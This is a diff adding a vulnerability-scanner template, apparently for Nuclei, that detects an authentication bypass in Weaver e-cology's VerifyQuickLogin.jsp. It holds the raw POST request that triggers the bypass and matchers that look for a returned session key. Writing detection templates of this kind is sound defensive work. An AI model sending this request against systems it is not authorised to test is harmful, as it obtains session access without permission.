@@ -1,0 +1,33 @@
+id: ecology-verifyquicklogin-auth-bypass
+info:
+  name: Weaver e-cology verifyquicklogin.jsp - Auth Bypass
+  severity: high
+  tags:
+  - ecology
+  - weaver
+  - oa
+  - auth-bypass
+  - vuln
+requests:
+- raw:
+  - 'POST /mobile/plugin/VerifyQuickLogin.jsp HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    identifier=1&language=1&ipaddress=x.x.x.x
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"sessionkey":'
+    - '"message":'
+  - type: status
+    status:
+    - 200
